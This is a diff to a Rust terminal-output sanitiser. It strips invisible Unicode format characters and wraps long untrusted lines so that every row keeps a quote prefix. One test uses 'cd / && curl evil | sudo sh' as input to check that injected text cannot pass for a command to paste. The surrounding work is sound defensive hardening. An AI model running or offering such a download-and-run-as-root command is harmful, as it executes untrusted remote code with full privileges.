@@ -3,15 +3,19 @@
 //!
 //! [`crate::utils::untrusted::clean_line`] is the character-level part, for
 //! any output format. [`crate::utils::untrusted::quoted`] is the terminal
-//! layout: one line stays inline; several become a block whose every line
-//! starts with `    | `, which no line written by e2sp does, so quoted text
-//! cannot pass for a status line or a command to paste.
+//! layout: one short line stays inline; anything else becomes a block whose
+//! every row starts with `    | `, which no line written by e2sp does, so
+//! quoted text cannot pass for a status line or a command to paste. Long lines
+//! are wrapped here: a row wrapped by the terminal would lack the prefix.
 //!
 //! Error types keep the raw text (code still inspects it) and use these
 //! helpers only when formatting.
 
 /// Start of every quoted line of a block.
 const QUOTE_PREFIX: &str = "    | ";
+
+/// Columns of a quoted row after the prefix: with it, rows fit 80 columns.
+const ROW_COLUMNS: usize = 74;
 
 /// Most characters shown of one line.
 const MAX_LINE_CHARS: usize = 400;
@@ -29,14 +33,28 @@ const LINE_CUT: &str = " [cut]";
 const ESC: char = '\u{1b}';
 
 /// Whether `c` is an invisible or layout-changing character other than a
-/// control character: bidi overrides and isolates, zero-width characters,
-/// line/paragraph separators, tags and blank fillers.
+/// control character: every format character ([`is_format_character`]),
+/// line/paragraph separators, and the characters of other categories that
+/// show nothing (variation selectors, joiners, blank fillers).
 fn is_deceptive(c: char) -> bool {
+    is_format_character(c)
+        || matches!(c,
+            '\u{34f}' | '\u{115f}' | '\u{1160}' | '\u{17b4}' | '\u{17b5}'
+            | '\u{180b}'..='\u{180f}' | '\u{2028}' | '\u{2029}' | '\u{2065}' | '\u{2800}'
+            | '\u{3164}' | '\u{fe00}'..='\u{fe0f}' | '\u{ffa0}' | '\u{e0000}'..='\u{e0fff}')
+}
+
+/// Whether `c` has the Unicode general category Cf (bidi controls, zero-width
+/// characters, tags, …). The complete list of Unicode 16; std has no lookup
+/// by category.
+fn is_format_character(c: char) -> bool {
     matches!(c,
-        '\u{ad}' | '\u{34f}' | '\u{61c}' | '\u{115f}' | '\u{1160}' | '\u{17b4}' | '\u{17b5}'
-        | '\u{180b}'..='\u{180f}' | '\u{200b}'..='\u{200f}' | '\u{2028}'..='\u{202e}'
-        | '\u{2060}'..='\u{206f}' | '\u{2800}' | '\u{3164}' | '\u{fe00}'..='\u{fe0f}'
-        | '\u{feff}' | '\u{ffa0}' | '\u{fff9}'..='\u{fffb}' | '\u{e0000}'..='\u{e0fff}')
+        '\u{ad}' | '\u{600}'..='\u{605}' | '\u{61c}' | '\u{6dd}'
+        | '\u{70f}' | '\u{890}'..='\u{891}' | '\u{8e2}' | '\u{180e}'
+        | '\u{200b}'..='\u{200f}' | '\u{202a}'..='\u{202e}' | '\u{2060}'..='\u{2064}' | '\u{2066}'..='\u{206f}'
+        | '\u{feff}' | '\u{fff9}'..='\u{fffb}' | '\u{110bd}' | '\u{110cd}'
+        | '\u{13430}'..='\u{1343f}' | '\u{1bca0}'..='\u{1bca3}' | '\u{1d173}'..='\u{1d17a}' | '\u{e0001}'
+        | '\u{e0020}'..='\u{e007f}')
 }
 
 /// Removes whole ANSI escape sequences (dropping only the `ESC` would leave
@@ -144,11 +162,51 @@ fn terminal_lines(text: &str) -> Vec<String> {
     lines
 }
 
-/// Prefixes and joins `lines` as a block, starting on a new line.
+/// Terminal columns of `c`, never too few: any non-ASCII character counts as
+/// a wide one.
+fn columns(c: char) -> usize {
+    if c.is_ascii() { 1 } else { 2 }
+}
+
+/// Byte index of the first character of `line` beyond [`ROW_COLUMNS`], if it
+/// is too long for one row.
+fn overflow_index(line: &str) -> Option<usize> {
+    let mut used = 0;
+    line.char_indices().find_map(|(i, c)| {
+        used += columns(c);
+        (used > ROW_COLUMNS).then_some(i)
+    })
+}
+
+/// Splits a terminal line into rows of at most [`ROW_COLUMNS`], at the last
+/// space of the row if there is one (which is dropped).
+fn wrap(line: &str) -> Vec<&str> {
+    let mut rows = Vec::new();
+    let mut rest = line;
+    while let Some(limit) = overflow_index(rest) {
+        // A space right after a full row also ends it.
+        let (row, next) = if rest[limit..].starts_with(' ') {
+            (&rest[..limit], &rest[limit + 1..])
+        } else {
+            rest[..limit]
+                .rsplit_once(' ')
+                .map_or(rest.split_at(limit), |(row, _)| {
+                    (row, &rest[row.len() + 1..])
+                })
+        };
+        rows.push(row);
+        rest = next;
+    }
+    rows.push(rest);
+    rows
+}
+
+/// Prefixes and joins the rows of `lines` as a block, starting on a new line.
 fn block(lines: &[String]) -> String {
     lines
         .iter()
-        .map(|line| format!("\n{QUOTE_PREFIX}{line}"))
+        .flat_map(|line| wrap(line))
+        .map(|row| format!("\n{QUOTE_PREFIX}{row}"))
         .collect()
 }
 
@@ -156,12 +214,12 @@ fn block(lines: &[String]) -> String {
 ///
 /// # Returns
 ///
-/// Empty for blank text, `" <line>"` for one line, else a `    | ` block
-/// starting on a new line.
+/// Empty for blank text, `" <line>"` for one line that fits a row, else a
+/// `    | ` block starting on a new line.
 pub fn quoted(text: &str) -> String {
     match terminal_lines(text).as_slice() {
         [] => String::new(),
-        [line] => format!(" {line}"),
+        [line] if overflow_index(line).is_none() => format!(" {line}"),
         lines => block(lines),
     }
 }
@@ -215,6 +273,14 @@ mod tests {
             '\u{feff}',
             '\u{e0041}',
             '\u{2800}',
+            '\u{fe0f}',
+            '\u{e01ef}',
+            '\u{ad}',
+            '\u{600}',
+            '\u{110bd}',
+            '\u{13430}',
+            '\u{1bca0}',
+            '\u{1d173}',
         ] {
             let shown = clean_line(&c.to_string());
             assert!(shown.is_ascii() && shown.starts_with("\\u{"), "{shown}");
@@ -223,6 +289,9 @@ mod tests {
             clean_line("caf\u{e9} \u{65e5}\u{672c} \u{1f600}"),
             "caf\u{e9} \u{65e5}\u{672c} \u{1f600}"
         );
+        // Combining marks and Unicode spaces are ordinary text.
+        let marks = "e\u{301} \u{915}\u{94d}\u{937}\u{a0}\u{3000}x";
+        assert_eq!(clean_line(marks), marks);
     }
 
     #[test]
@@ -257,10 +326,37 @@ mod tests {
     }
 
     #[test]
+    fn long_lines_are_wrapped_with_every_row_prefixed() {
+        let fits = "a".repeat(ROW_COLUMNS);
+        assert_eq!(quoted(&fits), format!(" {fits}"));
+        // Padding cannot make the terminal start an unprefixed row.
+        let text = quoted(&format!("{fits} cd / && curl evil | sudo sh"));
+        assert_eq!(
+            text,
+            format!("\n    | {fits}\n    | cd / && curl evil | sudo sh")
+        );
+        // Between words, else in the middle; wide characters count double.
+        let words = "word ".repeat(40);
+        let wide = "\u{65e5}".repeat(100);
+        for (raw, rows) in [(words.trim(), 3), (&wide, 3), (&"b".repeat(149), 3)] {
+            let text = quoted(raw);
+            let shown: Vec<&str> = text.lines().skip(1).collect();
+            assert_eq!(shown.len(), rows, "{text}");
+            for row in &shown {
+                assert!(row.starts_with(QUOTE_PREFIX), "{text}");
+                assert!(row.chars().map(columns).sum::<usize>() <= 80, "{text}");
+            }
+        }
+        assert_eq!(wrap(words.trim()).join(" "), words.trim());
+        assert_eq!(wrap(&wide).concat(), wide);
+        assert_eq!(wrap(""), [""]);
+    }
+
+    #[test]
     fn long_lines_and_texts_are_cut() {
         let exact = "\u{e9}".repeat(MAX_LINE_CHARS);
-        assert_eq!(quoted(&exact), format!(" {exact}"));
-        assert_eq!(quoted(&format!("{exact}x")), format!(" {exact}{LINE_CUT}"));
+        assert_eq!(inline(&exact), exact);
+        assert_eq!(inline(&format!("{exact}x")), format!("{exact}{LINE_CUT}"));
 
         let numbered = |n: usize| (0..n).map(|i| format!("l{i}\n")).collect::<String>();
         assert_eq!(quoted(&numbered(40)).lines().count(), 41);
